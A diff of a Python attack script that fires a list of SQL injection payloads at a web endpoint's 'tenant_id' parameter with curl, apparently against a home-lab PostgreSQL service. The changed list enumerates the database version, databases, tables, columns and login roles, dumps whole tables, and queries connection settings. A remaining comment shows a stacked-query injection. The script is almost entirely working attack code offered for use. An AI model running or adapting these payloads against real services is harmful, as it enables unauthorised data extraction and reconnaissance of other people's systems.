@@ -1,17 +1,49 @@
 #!/usr/bin env python3
 import os
-
+import time
 
 print(os.ctermid())
-payloads = ["select * from dummy_table", "select version()", "select count(*) from dummy_table", "select tablename from pg_tables where schemaname='public'", "select column_name, data_type from information_schema.columns where table_name='documents'", "select dataname, pg_database_size(datname) from pg_database", "select rolname from pg_roles where rolcanlogin=true"]
+payloads = [
+        # Core Versioning
+        "select version()", # List database version string
+        "select current_setting('server_version')", 
+
+        # Database info
+        "select datname from pg_database",
+        "select current_database(), pg_size_pretty(pg_database_size(current_database()))",
+        "select datname from pg_database where not datistemplate", # Get all database on server
+
+        # Table enumeration
+        "select tablename from pg_tables where schemaname='public'", # Dump all tables listed as public
+        "select table_schema, table_name from information_schema.tables",
+
+        # Data Dump dummy_table
+        "select * from dummy_table", # List all columns in dummy_table
+        "select count(*) from dummy_table", # List count of rows in dummy_table
+       
+        # Data Dump documents
+        "select * from documents",
+        "select column_name, data_type from information_schema.columns where table_name='documents'", # List all column names with their data type from documents
+
+        # Dump users and connection info
+        "select rolname from pg_roles where rolcanlogin=true", # List users that can login
+        "select rolname from pg_roles where rolcanlogin=true", # List PostgreSQL Users
+        "select count(*) as connections from pg_stat_activity", # Active DB connections
+        "select setting as current_setting from pg_settings where name = 'max_connections'", # List max allowed connections
+
+        # System stats
+        "select count(*) from pg_stat_activity",
+        "select extname, extversion from pg_extension",
+        ]
+
+
+
 for i in range(1):
     for payload in payloads:
+        print("Request {}".format(payload))
         inject = "curl -G --data-urlencode \"tenant_id={}\" http://compute.home.lab:5000/documents".format(payload)
         os.system(inject)
-
-# "curl -G --data-urlencode "tenant_id=select * from dummy_table" http://compute.home.lab:5000/documents"
-# "curl -G --data-urlencode "tenant_id=SELECT version();" http://compute.home.lab:5000/documents"
-# "curl -G --data-urlencode "tenant_id=AND pg_sleep(5)" http://compute.home.lab:5000/documents" ]
+        time.sleep(1)
 
 
 # curl "http://compute.home.lab:5000/documents?tenant_id=;SELECT%20version();"
